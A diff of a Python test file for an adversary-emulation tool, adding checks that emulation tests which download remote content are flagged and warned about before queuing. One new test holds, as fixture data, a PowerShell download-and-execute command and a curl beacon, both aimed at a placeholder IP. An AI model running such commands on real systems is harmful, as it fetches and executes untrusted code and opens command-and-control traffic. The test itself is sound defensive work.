@@ -27,7 +27,7 @@ from ogar.config import EmulationHost
 from ogar.db.models import ActionRequestRow, AuditLogRow, OperationRow
 from ogar.domain.models import Operation
 from ogar.emulation import service as emulation
-from ogar.emulation.atomics import load_tests
+from ogar.emulation.atomics import AtomicTest, load_tests
 from ogar.emulation.context import mission_window
 from ogar.knowledge.models import AssetInput, AssetKind
 from ogar.services import operations
@@ -265,13 +265,15 @@ async def test_emulation_over_the_api(
     found = (await client.get(f"{base}/emulation/tests", params={"technique": "T1110"})).json()
     spray = next(t for t in found if t["name"].startswith("Password Spray"))
     assert spray["guid"].startswith("90bc2e54") and spray["has_prerequisites"] is True
+    assert spray["fetches_remote"] is True
     assert spray["arguments"][0] == {
         "name": "user_file",
         "default": "/tmp/users.txt",
         "description": "File with the user names",
     }
     one = next(t for t in found if t["name"] == "Spray one user")
-    assert one["has_prerequisites"] is False and one["arguments"] == []
+    assert one["has_prerequisites"] is False and one["fetches_remote"] is False
+    assert one["arguments"] == []
     by_text = (
         await client.get(f"{base}/emulation/tests", params={"q": "spray", "limit": 1})
     ).json()
@@ -288,7 +290,9 @@ async def test_emulation_over_the_api(
     assert unknown.status_code == 422 and unknown.json()["code"] == "host_not_allowed"
     queued = await client.post(url, json=request)
     assert queued.status_code == 201
-    assert queued.json()["summary"].endswith("- HAS PREREQUISITES NOT RUN BY OGAR")
+    assert queued.json()["summary"].endswith(
+        "- HAS PREREQUISITES NOT RUN BY OGAR - DOWNLOADS FROM THE INTERNET"
+    )
     row = next(
         a
         for a in (await client.get(f"{base}/actions")).json()
@@ -296,6 +300,7 @@ async def test_emulation_over_the_api(
     )
     assert row["status"] == "pending"  # nothing ran
     assert row["preview"]["has_prerequisites"] is True
+    assert row["preview"]["fetches_remote"] is True
     assert row["preview"]["cleanup"] == "rm -f /tmp/users.txt"
 
     # verification of an action that has not run says so, and is audited as the caller's act
@@ -332,9 +337,35 @@ def test_prerequisites_are_parsed_listed_and_never_run(tmp_path: Path) -> None:
         }
     ]
     assert "curl" not in str(rendered) and "invalid" not in str(rendered)  # ... but never listed
+    assert spray.fetches_remote is True  # the install step curls a file
     assert not tests["Spray one user"].has_prerequisites
-    # the built-in lab set has no prerequisites
-    assert not any(t.has_prerequisites for t in load_tests(None))
+    assert not tests["Spray one user"].fetches_remote
+    # the built-in lab set has no prerequisites and no payload download (the beacon
+    # discards the body)
+    builtin = load_tests(None)
+    assert not any(t.has_prerequisites for t in builtin)
+    assert not any(t.fetches_remote for t in builtin)
+
+
+def test_an_executor_that_downloads_a_script_is_marked() -> None:
+    downloaded = AtomicTest(
+        technique_id="T1059.001",
+        name="Download and execute",
+        guid="aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee",
+        platforms=["windows"],
+        executor="powershell",
+        command="IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a.ps1')",
+    )
+    beacon = AtomicTest(
+        technique_id="T1071.001",
+        name="Beacon",
+        guid="bbbbbbbb-bbbb-cccc-dddd-eeeeeeeeeeee",
+        platforms=["linux"],
+        executor="sh",
+        command='curl -s -m 3 -o /dev/null "http://203.0.113.7/checkin" || true',
+    )
+    assert downloaded.fetches_remote is True
+    assert beacon.fetches_remote is False
 
 
 def test_cli_lists_prerequisite_tests_and_can_hide_them(tmp_path: Path) -> None:
@@ -349,7 +380,7 @@ def test_cli_lists_prerequisite_tests_and_can_hide_them(tmp_path: Path) -> None:
     )
     assert full.exit_code == 0, full.output
     spray = next(line for line in full.output.splitlines() if "Password Spray" in line)
-    assert "prereq" in spray
+    assert "prereq" in spray and "fetch" in spray
     self_contained = runner.invoke(
         cli.app,
         ["emulation", "tests", "--technique", "T1110.003", "--no-prereqs", "--config", str(config)],
